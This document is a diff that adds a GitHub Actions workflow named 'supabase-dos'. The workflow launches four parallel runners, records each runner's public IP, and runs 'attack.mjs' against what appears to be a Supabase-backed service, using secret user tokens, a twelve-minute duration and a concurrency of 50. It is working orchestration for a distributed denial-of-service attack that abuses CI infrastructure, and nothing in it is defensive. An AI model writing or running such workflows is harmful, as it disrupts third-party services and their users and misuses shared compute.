@@ -1,0 +1,33 @@
+name: supabase-dos
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
+jobs:
+  attack:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    strategy:
+      fail-fast: false
+      max-parallel: 4
+      matrix:
+        shard: [0, 1, 2, 3]
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version: 20
+      - name: Show runner IP
+        run: |
+          echo "shard=${{ matrix.shard }}"
+          curl -s -m 10 https://api.ipify.org || true
+          echo
+      - name: Run attack
+        env:
+          USER_TOKEN: ${{ secrets.USER_TOKEN }}
+          USER_SUB: ${{ secrets.USER_SUB }}
+          DURATION_MS: "720000"
+          CONCURRENCY: "50"
+        run: node attack.mjs --shard ${{ matrix.shard }}
